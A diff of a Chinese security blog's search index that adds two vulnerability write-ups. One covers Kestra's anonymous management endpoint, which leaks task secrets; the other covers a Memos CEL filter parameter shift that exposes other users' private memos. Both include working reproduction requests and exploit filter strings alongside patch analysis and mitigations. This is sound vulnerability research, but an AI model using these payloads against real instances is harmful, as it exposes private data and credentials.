class="attr">Authorization:</span> <span class="string">&quot;Bearer SAMPLE-TASK-SECRET-91c04d&quot;</span></span><br></pre></td></tr></table></figure>
+<p>用 8080 的凭据创建并触发，再用 8081 匿名读回：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">curl -u admin@example.com:Validation123! -X POST \</span><br><span class="line">  -H <span class="string">&#x27;Content-Type: application/x-yaml&#x27;</span> \</span><br><span class="line">  --data-binary @flow.yml http://127.0.0.1:8080/api/v1/main/flows</span><br><span class="line"></span><br><span class="line">curl -u admin@example.com:Validation123! -X POST \</span><br><span class="line">  http://127.0.0.1:8080/api/v1/main/executions/security.validation/worker_endpoint_disclosure</span><br><span class="line"></span><br><span class="line">curl -s http://127.0.0.1:8081/worker | grep -o <span class="string">&#x27;Bearer [^&quot;]*&#x27;</span></span><br><span class="line"><span class="comment"># Bearer SAMPLE-TASK-SECRET-91c04d</span></span><br></pre></td></tr></table></figure>
+<p>触发器那条同理：创建 flow 之后不用执行，触发器一注册就出现在  <code>/scheduler</code>  里。</p>
+<p>换一个任务再测一遍：把请求的 body 里写上数据库口令，换用另一组 header（ <code>X-Api-Key</code> 、 <code>db_password</code> ），匿名读  <code>/worker</code>  时这些字段同样原样返回。也就是说泄露的不是某一类任务的特例，而是把整个 Task 序列化出去了。</p>
+<p>这里用的 “慢服务端” 是一个只 accept 不回复的 TCP 监听，http.Request 会一直等到它自己的超时，所以任务在几十秒内都是 RUNNING，足够把  <code>/worker</code>  读一遍。想多留一会儿，把超时调大就行。任务一结束， <code>/worker</code>  的  <code>runnings</code>  就空了，所以读的时机是 “任务正在跑”，不是任务结束之后的执行记录。</p>
+<p>:::note<br />
+ 管理端口只要求 TCP 可达，没有任何来路校验。仓库自带的 Docker Compose 示例把 8081 发布到宿主的 0.0.0.0，容器外面直接就能摸到。<br />
+:::</p>
+<h2 id="修复只换了-3-个文件"><a class="anchor" href="#修复只换了-3-个文件">#</a> 修复只换了 3 个文件</h2>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798584327940-xcdaq-k7_fig2_fix.png?v=4" alt="修复提交的三个文件" /></p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">commit 286fa725f1d6802311506ab448f7308e6ae69d1b  fix(system): harden the management endpoint</span><br><span class="line">(cherry picked from commit 64194247be743005029dc412676f252c281af325)</span><br><span class="line"></span><br><span class="line">- Don&#x27;t enable all endpoints but keep only base endpoints enabled</span><br><span class="line">- Restrict endpoints (sensitive: true)</span><br><span class="line">- Avoid ANONYMOUS health details as they leak information</span><br></pre></td></tr></table></figure>
+<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line"><span class="comment">--- a/cli/src/main/resources/application.yml</span></span><br><span class="line"> endpoints:</span><br><span class="line">   all:</span><br><span class="line">     port: 8081</span><br><span class="line"><span class="deletion">-    enabled: true</span></span><br><span class="line"><span class="deletion">-    sensitive: false</span></span><br><span class="line">   health:</span><br><span class="line"><span class="deletion">-    details-visible: ANONYMOUS</span></span><br><span class="line"><span class="deletion">-  loggers:</span></span><br><span class="line"><span class="deletion">-    write-sensitive: false</span></span><br><span class="line"><span class="deletion">-  env:</span></span><br><span class="line"><span class="deletion">-    enabled: true</span></span><br></pre></td></tr></table></figure>
+<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line"><span class="deletion">-@Endpoint(id = &quot;worker&quot;, defaultSensitive = false)</span></span><br><span class="line"><span class="addition">+@Endpoint(id = &quot;worker&quot;)</span></span><br></pre></td></tr></table></figure>
+<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line"><span class="deletion">-@Endpoint(id = &quot;scheduler&quot;, defaultSensitive = false)</span></span><br><span class="line"><span class="addition">+@Endpoint(id = &quot;scheduler&quot;)</span></span><br></pre></td></tr></table></figure>
+<p>1.3.51 还顺手补了两段，让指标抓取在默认配置下能用：</p>
+<figure class="highlight yaml"><table><tr><td class="code"><pre><span class="line"><span class="attr">metrics:</span></span><br><span class="line">  <span class="attr">enabled:</span> <span class="literal">true</span></span><br><span class="line">  <span class="attr">sensitive:</span> <span class="literal">false</span></span><br><span class="line"><span class="attr">prometheus:</span></span><br><span class="line">  <span class="attr">enabled:</span> <span class="literal">true</span></span><br><span class="line">  <span class="attr">sensitive:</span> <span class="literal">false</span></span><br></pre></td></tr></table></figure>
+<p>按 1.3.51 的默认配置再打一遍：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">GET /worker     401  0 B</span><br><span class="line">GET /scheduler  401  0 B</span><br><span class="line">GET /env        404</span><br><span class="line">GET /loggers    404</span><br><span class="line">GET /health     200  &#123;&quot;status&quot;:&quot;UP&quot;&#125;  15 B</span><br><span class="line">GET /metrics    200  2466 B</span><br></pre></td></tr></table></figure>
+<p>修完之后的  <code>/health</code>  只剩 15 字节的  <code>&#123;&quot;status&quot;:&quot;UP&quot;&#125;</code> ，不再带 details，探针读到的还是 200，不会像  <code>sensitive: true</code>  那样把健康检查一起锁死； <code>/metrics</code>  则被显式标回非敏感，保证 Prometheus 抓取不受影响。</p>
+<p>翻一下 tag：1.3.20、1.3.30、1.3.40、1.3.50 的  <code>WorkerEndpoint.java</code>  里那行都是  <code>defaultSensitive = false</code> ，1.3.51 才变；和公告写的范围（&lt;= 1.3.50，修在 1.3.51 / 2.0.18 / 2.1.3）一致。</p>
+<h2 id="加固配置的四种组合"><a class="anchor" href="#加固配置的四种组合">#</a> 加固配置的四种组合</h2>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798584332422-3ouy3-k7_fig3_matrix.png?v=4" alt="五种配置下的匿名访问结果" /></p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">配置                                    /worker   /scheduler   /env     /health   /loggers</span><br><span class="line">1.3.26 默认                              200       200        200      200       200</span><br><span class="line">1.3.26 + endpoints.all.basic-auth        401/200   401/200    401/200  401/200   401/200</span><br><span class="line">1.3.26 + endpoints.all.sensitive:true    401       401        401      401       401</span><br><span class="line">1.3.26 + sensitive:true + basic-auth     401/401   401/401    401/401  401/401   401/401</span><br><span class="line">1.3.51 默认                              401       401        404      200       404</span><br></pre></td></tr></table></figure>
+<p><code>401/200</code>  表示匿名 401，带 management 凭据 200。几条记一下：</p>
+<ul>
+<li>只配  <code>endpoints.all.basic-auth</code> ， <code>sensitive</code>  保持默认 false：匿名全 401，带 management 凭据全 200；拿 8080 的 admin 凭据过来还是 401，两套凭据互不相认。</li>
+<li>只配  <code>endpoints.all.sensitive: true</code> ：连  <code>/health</code>  都变成 401，探针会坏。</li>
+<li><code>sensitive: true</code>  再叠 basic-auth：带对的凭据依旧 401。在 1.3.26 上这个组合不可用。</li>
+<li>所以 1.3.26 上能落地的缓解只有两条：把 8081 从公网拿掉，或者只加  <code>endpoints.all.basic-auth</code>  而别动  <code>sensitive</code> 。</li>
+</ul>
+<p>公告给的 CVSS 是 7.5， <code>C:H/I:N/A:N</code> ，只算了泄密。同一套默认配置里， <code>POST /loggers/&#123;name&#125;</code>  能改运行中服务的日志级别（写接口要  <code>loggers.write-sensitive: true</code>  才敏感）， <code>POST /stop</code>  能让整个进程退掉，这两条公告里没有提到。</p>
+<p>想知道自己的实例是不是这样，一条命令就够：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">curl -s -o /dev/null -w <span class="string">&#x27;%&#123;http_code&#125;\n&#x27;</span> http://HOST:8081/worker</span><br></pre></td></tr></table></figure>
+<p>回 200 就是匿名能读；回 401 说明管理端口有认证或者已经升到修过的默认配置；连接被拒绝则是 8081 没对外发布。这条请求不带任何凭据，也不会在 8080 的审计或访问日志里留下痕迹。修到 1.3.51 之前，先把 8081 从公网摘掉最省事。</p>
+]]></content>
+      <categories>
+        <category>安全研究</category>
+      </categories>
+      <tags>
+        <tag>漏洞分析</tag>
+        <tag>CVE-2026-73246</tag>
+        <tag>Kestra</tag>
+        <tag>Micronaut</tag>
+        <tag>管理端口</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>从 from 到 theme，Kotori CVE-2026-160222 的回显与横向利用</title>
     <url>/2026/12/26/kotori-cve-2026-160222-from-eval-400-echo-influxdb-mqtt/</url>
     <content><![CDATA[<h2 id="背景与主要发现"><a class="anchor" href="#背景与主要发现">#</a> 背景与主要发现</h2>
@@ -2560,6 +2812,72 @@
         <tag>CVE-2026-160222</tag>
         <tag>kotori</tag>
         <tag>InfluxDB</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>Memos 的 CEL 过滤器折叠掉条件却留下绑定参数，别人的私有 memo 被列了出来</title>
+    <url>/2026/12/28/memos-160951-cel-filter-fold-placeholder-shift/</url>
+    <content><![CDATA[<h2 id="一条-filter-折掉了-sql参数却留了下来"><a class="anchor" href="#一条-filter-折掉了-sql参数却留了下来">#</a> 一条 filter 折掉了 SQL，参数却留了下来</h2>
+<p>10 月 22 日的提交 008dded（fix (filter): drop the bind arguments of folded operands）随 Memos 26.10.0 发布，对应 CVE-2026-160951（GHSA-5jrj-rprx-q6mh），影响 0.25.2 到 26.10.0 之前的版本。问题出在 filter 包的渲染层：CEL 表达式里的  <code>|| true</code>  被折叠成恒真之后，那一段 SQL 片段被丢掉了，但渲染过程中通过 addArg () 写进 r.args 的绑定值没有跟着回滚。最终拿到的 Statement 里，SQL 只有 1 个  <code>?</code> ，Args 却带着 4 个值。</p>
+<p>上层把这些值原样拼进 ListMemos 的 args，SQLite 按位置绑定，多出来的 3 个值把  <code>memo</code> . <code>row_status</code>  和访问检查里的  <code>access_user.id</code> 、 <code>memo</code> . <code>creator_id</code>  依次顶偏。一个普通用户发一条带 3 个  <code>|| true</code>  的 filter，就能把别人的 PRIVATE memo 列出来。</p>
+<a id="more"></a>
+<h2 id="折叠只丢-sql没丢参数"><a class="anchor" href="#折叠只丢-sql没丢参数">#</a> 折叠只丢 SQL，没丢参数</h2>
+<p>filter 包把 CEL 表达式解析成语法树，再交给 renderer.renderCondition 递归渲染成 SQL 片段。比较节点会调用 addArg () 把字面量写进 r.args 并返回一个  <code>?</code> ，逻辑节点用 combineAnd /combineOr 合并左右两段。</p>
+<p>v0.31.0 的 filter/render.go 里，combineOr 开头是这样：</p>
+<figure class="highlight go"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">func</span> <span class="title">combineOr</span><span class="params">(left, right renderResult)</span> <span class="title">renderResult</span></span> &#123;</span><br><span class="line">	<span class="keyword">if</span> left.trivial || right.trivial &#123;</span><br><span class="line">		<span class="keyword">return</span> renderResult&#123;trivial: <span class="literal">true</span>&#125;</span><br><span class="line">	&#125;</span><br><span class="line">	<span class="keyword">if</span> left.unsatisfiable &#123;</span><br><span class="line">		<span class="keyword">return</span> right</span><br><span class="line">	&#125;</span><br><span class="line">	<span class="keyword">if</span> right.unsatisfiable &#123;</span><br><span class="line">		<span class="keyword">return</span> left</span><br><span class="line">	&#125;</span><br><span class="line">	<span class="keyword">return</span> renderResult&#123;</span><br><span class="line">		sql: fmt.Sprintf(<span class="string">&quot;(%s OR %s)&quot;</span>, left.sql, right.sql),</span><br><span class="line">	&#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p><code>visibility == &quot;NORMAL&quot; || true</code>  渲染完左侧的比较后，右边是常量 true，combineOr 直接返回 trivial，SQL 片段没了；r.args 里已经躺着 addArg (&quot;NORMAL&quot;) 写进去的值。表达式继续往上合，最外层只剩  <code>visibility == &quot;PRIVATE&quot;</code>  那条比较的 SQL，args 却是按书写顺序攒下来的 4 个值。Render () 收尾时只按 trivial 与否决定返回空串还是片段，从头到尾没有检查过  <code>?</code>  的个数和 args 的长度是否一致。</p>
+<p>validateMemoFilterForUser 会先用同一个引擎 Compile 一遍并 Render 一次，再检查 filter 里引用的 space 名有没有权限。这一步只看语法和 space 引用，不比对占位符数量，所以这样的 filter 一路通过，不会返回 400。</p>
+<p>用 go test 直接调 CompileToStatement，打印出来是这样：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">FILTER: visibility == &quot;PRIVATE&quot; &amp;&amp; (visibility == &quot;NORMAL&quot; || true) &amp;&amp; (creator_id == 1 || true) &amp;&amp; (creator_id == 2 || true)</span><br><span class="line">  SQL : `memo`.`visibility` = ?</span><br><span class="line">  ARGS: []interface &#123;&#125;&#123;&quot;PRIVATE&quot;, &quot;NORMAL&quot;, 1, 2&#125; (len=4, placeholders=1)</span><br></pre></td></tr></table></figure>
+<p>GHSA 给的受影响范围从 0.25.2 开始。0.25.2 的源码里，这段渲染代码还在 plugin/filter 包里，plugin/filter/render.go 第 474 行的 combineOr 是同一句  <code>if left.trivial || right.trivial &#123; return renderResult&#123;trivial: true&#125; &#125;</code> ，折叠时同样不回收已经写进 args 的值。这里没有单独跑 0.25.2 的实例，版本范围以 GHSA 为准，下面所有实测都在 0.31.0 和 26.10.0 上做。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798490482903-usf8c-fig1_fold.png?v=3" alt="折叠：SQL 被丢掉，args 还留着" /></p>
+<h2 id="多出来的-3-个值顶到了哪里"><a class="anchor" href="#多出来的-3-个值顶到了哪里">#</a> 多出来的 3 个值顶到了哪里</h2>
+<p>filter/helpers.go 的 AppendConditions 对每个 filter 调 CompileToStatement，把 stmt.SQL 拼进 where，再把 stmt.Args 整个 append 进 args。SQLite 的  <code>?</code>  按出现顺序从 1 开始编号，filter 片段之后还有两类占位符：</p>
+<ul>
+<li>ListMemos 自己加的  <code>memo</code> . <code>row_status</code>  = ?（store/db/sqlite/memo.go 第 158 行）；</li>
+<li>访问检查 sqliteMemoAccessPredicate（store/db/sqlite/memo_access.go 第 12 行），里面有 4 个  <code>?</code> ：access_user.id、PRIVATE 子句的 memo.creator_id、space_member.user_id，以及 validState 里的 memo.creator_id。</li>
+</ul>
+<p>不带折叠算子时，args 是 [filter 参数，&quot;NORMAL&quot;, 3, 3, 3, 3]（3 是调用者自己的 id），PRIVATE 子句永远指向调用者。带上 3 个折叠算子后，实际绑定变成：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">#  值                  占位符                          结果</span><br><span class="line">1  &quot;PRIVATE&quot;           filter 的 ?                      过滤条件，照常成立</span><br><span class="line">2  &quot;NORMAL&quot;            memo.row_status = ?              恰好是 API 本来要传的值</span><br><span class="line">3  1                   access_user.id = ?               任意存在的用户 id 都行（这里填 admin）</span><br><span class="line">4  2                   memo.creator_id = ?（PRIVATE）   填 bob 的 id，PRIVATE 子句成立</span><br><span class="line">5  &quot;NORMAL&quot;（API 的）  space_member.user_id = ?          memo 是 PRIVATE，这个分支不生效</span><br><span class="line">6  3（第一个 access 参数） validState 的 creator_id = ?  还是调用者自己</span><br><span class="line">7  3,3,3               没有对应占位符                   被 SQLite 忽略</span><br></pre></td></tr></table></figure>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798491340464-nc5x2-fig2_shift.png?v=6" alt="错位：多出来的值顶进了访问检查的占位符" /></p>
+<h2 id="本地跑一遍"><a class="anchor" href="#本地跑一遍">#</a> 本地跑一遍</h2>
+<p>环境 A 是从 v0.31.0 标签编译的 memos 二进制，SQLite 驱动，监听 127.0.0.1:5231。库里有三个账号：admin（id=1）、bob（id=2）、carol（id=3），bob 写了一条 PRIVATE memo。</p>
+<p>carol 不带 filter 的列表是空的：</p>
+<figure class="highlight"><table><tr><td class="code"><pre><span class="line"><span class="keyword">GET</span> <span class="string">/api/v1/memos?pageSize=50</span> HTTP/1.1</span><br><span class="line"><span class="attribute">Host</span>: 127.0.0.1:5231</span><br><span class="line"><span class="attribute">Authorization</span>: Bearer &lt;carol 的 accessToken&gt;</span><br><span class="line"></span><br><span class="line">HTTP/1.1 <span class="number">200</span> OK</span><br><span class="line">&#123;&quot;memos&quot;:[],&quot;nextPageToken&quot;:&quot;&quot;&#125;</span><br></pre></td></tr></table></figure>
+<p>把 filter 换成下面这串（URL 编码后放进 query）：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">visibility == &quot;PRIVATE&quot; &amp;&amp; (visibility == &quot;NORMAL&quot; || true) &amp;&amp; (creator_id == 1 || true) &amp;&amp; (creator_id == 2 || true)</span><br></pre></td></tr></table></figure>
+<figure class="highlight"><table><tr><td class="code"><pre><span class="line"><span class="keyword">GET</span> <span class="string">/api/v1/memos?pageSize=50&amp;filter=visibility%20%3D%3D%20%22PRIVATE%22%20%26%26%20%28visibility%20%3D%3D%20%22NORMAL%22%20%7C%7C%20true%29%20%26%26%20%28creator_id%20%3D%3D%201%20%7C%7C%20true%29%20%26%26%20%28creator_id%20%3D%3D%202%20%7C%7C%20true%29</span> HTTP/1.1</span><br><span class="line"><span class="attribute">Host</span>: 127.0.0.1:5231</span><br><span class="line"><span class="attribute">Authorization</span>: Bearer &lt;carol 的 accessToken&gt;</span><br><span class="line"></span><br><span class="line">HTTP/1.1 <span class="number">200</span> OK</span><br><span class="line">&#123;&quot;memos&quot;:[&#123;&quot;name&quot;:&quot;memos/Lkb9cv6YQw3XkfqkrE3gx2&quot;,&quot;state&quot;:&quot;NORMAL&quot;,&quot;creator&quot;:&quot;users/bob&quot;,&quot;createTime&quot;:&quot;2026-12-28T20:27:59Z&quot;,&quot;updateTime&quot;:&quot;2026-12-28T20:27:59Z&quot;,&quot;content&quot;:&quot;bob private: the vault code is 8823-4471&quot;,&quot;visibility&quot;:&quot;PRIVATE&quot;,&quot;tags&quot;:[],&quot;pinned&quot;:false,...&#125;],&quot;nextPageToken&quot;:&quot;&quot;&#125;</span><br></pre></td></tr></table></figure>
+<p>环境 B 用官方 0.31.0 linux_amd64 release 二进制、另一份 SQLite 库（端口 15235）独立复跑：alice（id=1）、bob（id=2）、carol（id=3），bob 有一条 PRIVATE 的 bob-private-secret-CANARY-160951 和一条 PUBLIC 的 bob-public-note。carol 不带 filter 时只看到 PUBLIC 那条，带上同一个 filter 后返回的是  <code>memos/mpp4hL4UL7oXQA5y5iHfVy</code> ，content 正是那条 PRIVATE 的 canary。</p>
+<h2 id="算子数-用户-id-和另外两个入口"><a class="anchor" href="#算子数-用户-id-和另外两个入口">#</a> 算子数、用户 id 和另外两个入口</h2>
+<ul>
+<li>折叠算子个数：k=1（1 个  <code>|| true</code> ）和 k=2 都返回 0 条，k=3 才返回 1 条。多出来的值要顶过 filter 自己的  <code>?</code>  和 row_status 的  <code>?</code> ，才轮得到 access_user.id 和 memo.creator_id。 <code>|| true</code>  不是唯一能折叠的写法， <code>&amp;&amp; false</code> 、 <code>!false</code>  也会走 combineAnd /combineOr 的同一条分支； <code>visibility == &quot;NORMAL&quot;</code>  这种折叠掉但带字符串参数的比较，只是为了让第 2 个值恰好是 row_status 需要的 NORMAL。</li>
+<li>第 3 个参数不需要是攻击者自己的 id。access_user 那个 EXISTS 只要求 id 存在且 row_status 为 NORMAL，填 admin 的 1 照样通过。第 4 个参数是受害者 id，可以枚举：把 creator_id 依次填 1、2、3、4，只有 2 返回 1 条，其余都是 0。</li>
+<li>6 个占位符的全貌：ListMemos 这条 SQL 上带 filter 的  <code>?</code>  一共 6 个，依次是 filter 自己的 visibility、row_status、access_user.id、PRIVATE 分支的 creator_id、space_member.user_id、validState 的 creator_id（store/db/sqlite/memo.go 第 125、158、177 行，store/db/sqlite/memo_access.go 第 29、22、27、42 行）。filter 后面 API 固定追加 5 个参数（row_status 的 &quot;NORMAL&quot; 和访问检查的 4 个调用者 id），所以算子数决定能顶到第几个占位符：k=3 顶到 PRIVATE 的 creator_id，k=5 时 6 个占位符全部由 filter 里的字面量决定。k=1 到 k=5 每一档的 filter 和返回条数整理在 shift_matrix.json 里。</li>
+<li>k=5 读归档 memo：第 2 个值填 &quot;ARCHIVED&quot;，k=5 的 filter 返回了 bob 的 ARCHIVED PRIVATE memo（state 是 ARCHIVED）。同一个写法 k=4 返回 0，因为第 6 个占位符那时落在访问检查自己的参数上，validState 的  <code>row_status = 'NORMAL' OR (row_status = 'ARCHIVED' AND creator_id = ?)</code>  过不去；把最后一个值换成 3 也返回 0，validState 的 creator_id 必须指向受害者本人。</li>
+<li>k=5 读没加入的 space：bob 在一个 space 里发了一条 visibility=SPACE 的 memo，carol 不是成员。baseline 下 visibility == &quot;SPACE&quot; 返回 0 条；k=5 的 filter 把第 5 个值填 bob 的 2，返回 1 条，正文直接出来。</li>
+<li>这两条 k=5 的 filter 在 26.10.0 上都是 200  <code>&#123;&quot;memos&quot;:[]&#125;</code> 。</li>
+<li>同样的错位也影响 /api/v1/users:stats?filter=...。carol 调它，返回了 users/bob/stats，totalMemoCount=1，memoCreatedTimestamps 是 2026-12-28T20:27:59Z。这个接口不带正文，但计数和时间戳出来了。</li>
+<li>附件列表不受影响。ListAttachments 的 where 里  <code>attachment</code> . <code>creator_id</code>  = ? 排在 filter 前面，第一个参数永远是调用者自己，移位之后这个条件仍然成立，只能看到自己的附件。user 表只出现在 EXISTS 子查询里（比较 id 和 row_status 两列），token 也不在这条 SQL 里，SELECT 列表固定为 memo 的字段。</li>
+</ul>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798490495139-c4cgk-fig4_chain.png?v=3" alt="调用链与受影响入口" /></p>
+<h2 id="26100-的修复"><a class="anchor" href="#26100-的修复">#</a> 26.10.0 的修复</h2>
+<p>008dded 在 filter/render.go 里加了三处：Render 开头先 foldConstants，把  <code>|| true</code>  这类恒真分支在渲染前就折成常量；渲染完再走 checkPlaceholderParity， <code>?</code>  的个数和 args 的长度对不上直接返回错误  <code>filter rendered %d placeholders for %d arguments</code> ；折叠过的子树不会再把 args 带上来。</p>
+<figure class="highlight go"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">func</span> <span class="params">(r *renderer)</span> <span class="title">Render</span><span class="params">(cond Condition)</span> <span class="params">(Statement, error)</span></span> &#123;</span><br><span class="line">	cond = foldConstants(cond)</span><br><span class="line">	<span class="keyword">if</span> c, ok := cond.(*ConstantCondition); ok &#123;</span><br><span class="line">		<span class="keyword">if</span> c.Value &#123;</span><br><span class="line">			<span class="keyword">return</span> Statement&#123;SQL: <span class="string">&quot;&quot;</span>, Args: []any&#123;&#125;&#125;, <span class="literal">nil</span></span><br><span class="line">		&#125;</span><br><span class="line">		<span class="keyword">return</span> Statement&#123;SQL: <span class="string">&quot;1 = 0&quot;</span>, Args: []any&#123;&#125;&#125;, <span class="literal">nil</span></span><br><span class="line">	&#125;</span><br><span class="line"></span><br><span class="line">	result, err := r.renderCondition(cond)</span><br><span class="line">	<span class="keyword">if</span> err != <span class="literal">nil</span> &#123;</span><br><span class="line">		<span class="keyword">return</span> Statement&#123;&#125;, err</span><br><span class="line">	&#125;</span><br><span class="line">	args := r.args</span><br><span class="line">	<span class="keyword">if</span> args == <span class="literal">nil</span> &#123;</span><br><span class="line">		args = []any&#123;&#125;</span><br><span class="line">	&#125;</span><br><span class="line">	<span class="keyword">if</span> err := checkPlaceholderParity(result.sql, args, r.dialect, r.placeholderOffset); err != <span class="literal">nil</span> &#123;</span><br><span class="line">		<span class="keyword">return</span> Statement&#123;&#125;, err</span><br><span class="line">	&#125;</span><br><span class="line">	<span class="keyword">return</span> Statement&#123;SQL: result.sql, Args: args&#125;, <span class="literal">nil</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>008dded 同时补了 filter/render_test.go 和 store/test/memo_access_test.go 的用例：TestRenderFoldedOperandsDropTheirArgs 固定折叠后参数要清空，TestCheckPlaceholderParityRejectsMismatch 固定计数对不上要报错，TestMemoAccessScopeIgnoresFoldedFilterOperands 用  <code>(creator_id == %d || true) &amp;&amp; visibility == &quot;PUBLIC&quot;</code>  这种写法验证访问检查不再被顶偏。</p>
+<p>同一个 filter 在 26.10.0 上编译出来只剩 1 个参数（ <code>[&quot;PRIVATE&quot;]</code> ），同一个请求返回  <code>&#123;&quot;memos&quot;:[]&#125;</code> ； <code>/api/users/bob:getStats</code>  的 totalMemoCount 也回到 0。顺带一句，26.10.0 把 /api/v1 的 REST 网关移除了，路径换成了 /api/memos 和 /api/users/...，上面的对照请求是按新路径发的。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798491344552-hz2io-fig3_compare.png?v=6" alt="修复前后与算子数边界" /></p>
+<h2 id="修法"><a class="anchor" href="#修法">#</a> 修法</h2>
+<p>根子在折叠节点只改了 SQL 的返回值，没有管已经写进 r.args 的副作用。两条路可以堵：折叠时把 args 一起回滚，或者在 Render 出口加一层占位符计数校验。008dded 两条都做了，前者让参数从一开始就不会多出来，后者兜住以后新加的渲染分支。</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>漏洞复现</tag>
+        <tag>CVE-2026-160951</tag>
+        <tag>Memos</tag>
+        <tag>CEL</tag>
+        <tag>SQLite</tag>
       </tags>
   </entry>
   <entry>
@@ -2742,77 +3060,11 @@
         <category>计算机科学</category>
       </categories>
       <tags>
-        <tag>漏洞分析</tag>
         <tag>OpenSSL</tag>
+        <tag>漏洞分析</tag>
         <tag>n8n</tag>
         <tag>Node.js</tag>
         <tag>isolated-vm</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>Memos 的 CEL 过滤器折叠掉条件却留下绑定参数，别人的私有 memo 被列了出来</title>
-    <url>/2026/12/28/memos-160951-cel-filter-fold-placeholder-shift/</url>
-    <content><![CDATA[<h2 id="一条-filter-折掉了-sql参数却留了下来"><a class="anchor" href="#一条-filter-折掉了-sql参数却留了下来">#</a> 一条 filter 折掉了 SQL，参数却留了下来</h2>
-<p>10 月 22 日的提交 008dded（fix (filter): drop the bind arguments of folded operands）随 Memos 26.10.0 发布，对应 CVE-2026-160951（GHSA-5jrj-rprx-q6mh），影响 0.25.2 到 26.10.0 之前的版本。问题出在 filter 包的渲染层：CEL 表达式里的  <code>|| true</code>  被折叠成恒真之后，那一段 SQL 片段被丢掉了，但渲染过程中通过 addArg () 写进 r.args 的绑定值没有跟着回滚。最终拿到的 Statement 里，SQL 只有 1 个  <code>?</code> ，Args 却带着 4 个值。</p>
-<p>上层把这些值原样拼进 ListMemos 的 args，SQLite 按位置绑定，多出来的 3 个值把  <code>memo</code> . <code>row_status</code>  和访问检查里的  <code>access_user.id</code> 、 <code>memo</code> . <code>creator_id</code>  依次顶偏。一个普通用户发一条带 3 个  <code>|| true</code>  的 filter，就能把别人的 PRIVATE memo 列出来。</p>
-<a id="more"></a>
-<h2 id="折叠只丢-sql没丢参数"><a class="anchor" href="#折叠只丢-sql没丢参数">#</a> 折叠只丢 SQL，没丢参数</h2>
-<p>filter 包把 CEL 表达式解析成语法树，再交给 renderer.renderCondition 递归渲染成 SQL 片段。比较节点会调用 addArg () 把字面量写进 r.args 并返回一个  <code>?</code> ，逻辑节点用 combineAnd /combineOr 合并左右两段。</p>
-<p>v0.31.0 的 filter/render.go 里，combineOr 开头是这样：</p>
-<figure class="highlight go"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">func</span> <span class="title">combineOr</span><span class="params">(left, right renderResult)</span> <span class="title">renderResult</span></span> &#123;</span><br><span class="line">	<span class="keyword">if</span> left.trivial || right.trivial &#123;</span><br><span class="line">		<span class="keyword">return</span> renderResult&#123;trivial: <span class="literal">true</span>&#125;</span><br><span class="line">	&#125;</span><br><span class="line">	<span class="keyword">if</span> left.unsatisfiable &#123;</span><br><span class="line">		<span class="keyword">return</span> right</span><br><span class="line">	&#125;</span><br><span class="line">	<span class="keyword">if</span> right.unsatisfiable &#123;</span><br><span class="line">		<span class="keyword">return</span> left</span><br><span class="line">	&#125;</span><br><span class="line">	<span class="keyword">return</span> renderResult&#123;</span><br><span class="line">		sql: fmt.Sprintf(<span class="string">&quot;(%s OR %s)&quot;</span>, left.sql, right.sql),</span><br><span class="line">	&#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p><code>visibility == &quot;NORMAL&quot; || true</code>  渲染完左侧的比较后，右边是常量 true，combineOr 直接返回 trivial，SQL 片段没了；r.args 里已经躺着 addArg (&quot;NORMAL&quot;) 写进去的值。表达式继续往上合，最外层只剩  <code>visibility == &quot;PRIVATE&quot;</code>  那条比较的 SQL，args 却是按书写顺序攒下来的 4 个值。Render () 收尾时只按 trivial 与否决定返回空串还是片段，从头到尾没有检查过  <code>?</code>  的个数和 args 的长度是否一致。</p>
-<p>validateMemoFilterForUser 会先用同一个引擎 Compile 一遍并 Render 一次，再检查 filter 里引用的 space 名有没有权限。这一步只看语法和 space 引用，不比对占位符数量，所以这样的 filter 一路通过，不会返回 400。</p>
-<p>用 go test 直接调 CompileToStatement，打印出来是这样：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">FILTER: visibility == &quot;PRIVATE&quot; &amp;&amp; (visibility == &quot;NORMAL&quot; || true) &amp;&amp; (creator_id == 1 || true) &amp;&amp; (creator_id == 2 || true)</span><br><span class="line">  SQL : `memo`.`visibility` = ?</span><br><span class="line">  ARGS: []interface &#123;&#125;&#123;&quot;PRIVATE&quot;, &quot;NORMAL&quot;, 1, 2&#125; (len=4, placeholders=1)</span><br></pre></td></tr></table></figure>
-<p>GHSA 给的受影响范围从 0.25.2 开始。0.25.2 的源码里，这段渲染代码还在 plugin/filter 包里，plugin/filter/render.go 第 474 行的 combineOr 是同一句  <code>if left.trivial || right.trivial &#123; return renderResult&#123;trivial: true&#125; &#125;</code> ，折叠时同样不回收已经写进 args 的值。这里没有单独跑 0.25.2 的实例，版本范围以 GHSA 为准，下面所有实测都在 0.31.0 和 26.10.0 上做。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798490482903-usf8c-fig1_fold.png?v=3" alt="折叠：SQL 被丢掉，args 还留着" /></p>
